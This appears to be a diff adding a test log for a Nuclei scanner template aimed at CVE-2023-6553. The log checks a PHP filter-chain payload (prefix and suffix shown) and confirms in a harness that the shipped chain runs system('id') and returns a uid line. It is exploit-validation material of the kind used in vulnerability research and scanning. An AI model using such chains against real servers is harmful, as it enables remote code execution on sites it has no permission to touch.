@@ -1,0 +1,23 @@
+template          : experiments/methods/nuclei/templates/derived/CVE-2023-6553-impact.yaml
+Content-Dir bytes : 7725
+chain prefix      : php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-e…
+chain suffix      : …onvert.base64-decode/resource=php://temp
+regenerated == shipped : True
+  shipped    payload= 39B chain= 7725B header_line= 7738B
+  print-only payload= 21B chain= 4114B header_line= 4127B
+  full loop  payload= 67B chain=13757B header_line=13770B
+
+-- control: ob_start(); system('id'); ob_end_clean(); exit; (print-only) --
+stdout bytes      : 0
+id line present   : False
+
+-- rev. 1 chain (print-only payload) through the same harness --
+stdout bytes      : 0
+id line present   : False
+
+-- shipped chain: ob_start(); include(chain); ob_end_clean(); exit; --
+stdout bytes      : 124
+id line present   : True
+first bytes       : b'uid=1000(walkzz) gid=1000(walkzz) groups=1000(walkzz),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users),1001(dock'
+
+RESULT            : PASS
